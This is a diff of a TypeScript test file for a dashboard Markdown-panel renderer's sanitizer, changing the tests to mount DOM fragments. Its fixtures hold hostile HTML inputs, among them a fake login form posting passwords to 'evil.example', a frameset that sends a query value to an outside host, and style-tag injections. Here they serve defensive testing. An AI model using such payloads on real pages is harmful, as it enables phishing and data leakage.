@@ -21,13 +21,14 @@ import { sanitizeMarkdownPanel } from "@/utils/dashboard/markdownPanelSanitizer"
 const FORM_PAYLOAD =
   '<form action="https://evil.example/x"><input type="password" name="p"><button>Login</button></form>';
 
-const render = (content: string, value: unknown) => {
+const mount = (fragment: DocumentFragment): HTMLDivElement => {
   const container = document.createElement("div");
-  container.innerHTML = renderMarkdownPanel(content, {
-    values: [{ name: "x", type: "textbox", value }],
-  });
+  container.append(fragment);
   return container;
 };
+
+const render = (content: string, value: unknown) =>
+  mount(renderMarkdownPanel(content, { values: [{ name: "x", type: "textbox", value }] }));
 
 describe("renderMarkdownPanel", () => {
   it("renders a URL-supplied form payload as text, not as a form", () => {
@@ -136,8 +137,7 @@ describe("renderMarkdownPanel", () => {
       "# Hi\n\nsome text\n\n<style>body{display:none}</style>",
       "hello <style>body{display:none}</style>",
     ]) {
-      const container = document.createElement("div");
-      container.innerHTML = renderMarkdownPanel(md, {});
+      const container = mount(renderMarkdownPanel(md, {}));
 
       expect(container.querySelector("style")).toBeNull();
     }
@@ -145,11 +145,8 @@ describe("renderMarkdownPanel", () => {
 });
 
 describe("renderMarkdownPanel resource guard", () => {
-  const renderWith = (content: string, values: unknown[]) => {
-    const container = document.createElement("div");
-    container.innerHTML = renderMarkdownPanel(content, { values });
-    return container;
-  };
+  const renderWith = (content: string, values: unknown[]) =>
+    mount(renderMarkdownPanel(content, { values }));
 
   const QUERY_VAR = { name: "e", type: "query_values", value: "alice@corp.example" };
 
@@ -185,12 +182,12 @@ describe("renderMarkdownPanel resource guard", () => {
     expect(out.querySelector("span")?.getAttribute("style")).toBe("background:url()");
   });
 
-  it("renders a frameset document as an empty string", () => {
-    expect(
-      renderMarkdownPanel('<frameset><frame src="https://x.example/?v=${e}"></frameset>', {
-        values: [QUERY_VAR],
-      }),
-    ).toBe("");
+  it("renders a frameset document as an empty fragment", () => {
+    const out = renderWith('<frameset><frame src="https://x.example/?v=${e}"></frameset>', [
+      QUERY_VAR,
+    ]);
+
+    expect(out.innerHTML).toBe("");
   });
 
   it("drops data-derived url() in an SVG filter attribute", () => {
@@ -247,8 +244,8 @@ describe("renderMarkdownPanel resource guard", () => {
   it("renders Markdown without variables exactly as the sanitizer does", () => {
     const md = "# T\n\n![s](https://cdn.example/logo.png) [l](https://other.example/)";
 
-    expect(renderMarkdownPanel(md, { values: [] })).toBe(
-      sanitizeMarkdownPanel(marked(md) as string),
+    expect(mount(renderMarkdownPanel(md, { values: [] })).innerHTML).toBe(
+      mount(sanitizeMarkdownPanel(marked(md) as string)).innerHTML,
     );
   });
 });
